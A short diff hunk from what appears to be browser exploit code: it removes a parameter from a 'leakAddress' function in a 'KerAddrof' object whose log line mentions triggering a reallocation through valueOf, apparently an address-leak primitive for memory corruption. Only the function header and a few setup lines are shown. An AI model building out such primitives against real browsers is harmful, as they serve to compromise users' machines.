@@ -1,5 +1,5 @@
 window.KerAddrof = {
-    leakAddress: async function(staleWrapper, structArr) {
+    leakAddress: async function(staleWrapper) {
         KerUtils.log("Addrof", "Triggering realloc via valueOf...", "warn");
         let leakedDouble = 0;
         try {
